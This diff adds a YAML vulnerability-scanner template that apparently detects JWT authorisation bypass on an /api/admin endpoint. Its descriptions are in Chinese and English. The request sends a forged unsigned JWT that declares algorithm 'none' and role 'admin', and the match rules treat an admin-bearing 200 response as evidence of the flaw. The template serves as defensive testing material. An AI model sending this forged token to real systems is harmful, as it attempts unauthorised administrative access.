@@ -1,0 +1,102 @@
+Checked: false
+Id: 8
+VulnIde: vuln-go-2007
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /api/admin
+    Headers: 'Content-Type: application/json'
+    PostData: '{"token":"eyJhbGciOiJub25lIn0.eyJyb2xlIjoiYWRtaW4ifQ."}'
+    AdditionalParams: ""
+    Remark: 向 JSON 接口提交查询，检查响应字段是否泄露数据
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: admin
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: role
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: not_contains
+    Content: token expired
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: not_contains
+    Content: permission denied
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-863
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - auth-bypass
+  - jwt
+  - graphql
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: JWT 越权接口
+    Description: |-
+      弱 JWT 访问管理接口
+      向 `/api/admin` 提交 `{"token":"eyJhbGciOiJub25lIn0.eyJyb2xlIjoiYWRtaW4ifQ."}` 后，响应（期望字段 `role`）出现 `admin`，说明接口未鉴权即返回了业务数据。
+      端点/字段按示例写死，需按实际接口调整；特征串 `admin` 过短时可能被正常响应命中，建议人工复核证据。
+      本模版由 Go 热加载 POC 迁移而来（2026-09-20）：同一批检测逻辑改用 yaml 引擎实现，加载与执行都不再经过 yaegi 解释器。
+    Solution: JWT 密钥管理
+    AffectedProducts: 暴露 JSON/GraphQL 接口的应用（示例端点 /api/admin）
+  en:
+    Name: JWT Unauthorized API Access
+    Description: |-
+      Weak JWT access to the admin API
+      After submitting `{"token":"eyJhbGciOiJub25lIn0.eyJyb2xlIjoiYWRtaW4ifQ."}` to `/api/admin`, the response (expected field `role`) contains `admin`, indicating that the endpoint returns business data without authentication.
+      The endpoint/fields are hardcoded as examples and must be adjusted to the actual interface; when the signature string `admin` is too short it may be matched by normal responses, so manual review of the evidence is recommended.
+      Migrated from Go hot-load POC (2026-09-20): the same batch of detection logic is now implemented with the yaml engine, and loading and execution no longer go through the yaegi interpreter.
+    Solution: JWT key management
+    AffectedProducts: Applications exposing JSON/GraphQL endpoints (example endpoint /api/admin)
+PocType: yaml
+AddTime: 2026-10-22T14:42:37.7424477+08:00
+References: https://owasp.org/www-community/vulnerabilities/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: 0a9edc1b26881951b15578d392476979
+Vip: 0
